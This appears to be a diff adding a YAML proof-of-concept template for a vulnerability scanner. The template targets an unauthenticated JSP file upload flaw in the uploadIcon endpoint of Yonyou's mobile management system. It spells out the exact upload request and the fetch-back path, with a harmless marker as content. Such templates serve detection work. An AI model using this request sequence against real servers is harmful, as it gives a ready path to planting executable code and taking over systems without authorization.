@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3190
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /maportal/news/uploadIcon?imgName=tssvrfy1
+    Headers: 'Content-Type: multipart/form-data; boundary=TssBoundary7361'
+    PostData: "--TssBoundary7361\r\nContent-Disposition: form-data; name=\"iconFile\"; filename=\"tssvrfy1.jsp\"\r\nContent-Type: application/octet-stream\r\n\r\ntsstest123\r\n--TssBoundary7361--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /maupload/news/tssvrfy1.jsp
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 78
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友移动管理系统uploadIcon任意文件上传漏洞
+    Description: |-
+      用友移动系统管理是用友公司推出的一款移动办公解决方案，旨在帮助企业实现移动办公、提高管理效率和员工工作灵活性。它提供了一系列功能和工具，方便用户在移动设备上管理和处理企业的系统和业务。用友移动管理系统 uploadIcon接口存在任意文件上传漏洞，未经授权攻击者通过漏洞上传任意文件，最终可以获取服务器权限。
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：原文请求与回读路径：POST /maportal/news/uploadIcon?imgName=1 上传 1.jsp 后文件位于 /maupload/news/1.jsp（imgName 参数参与保存名、未授权）；imgName 与上传文件名配合设置保证保存名确定，回读证据为正文回显标记 tsstest123。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: app="用友-移动系统管理" - 登录页面
+  en:
+    Name: Yonyou Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/vrwbmvn35d3l2dqt
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
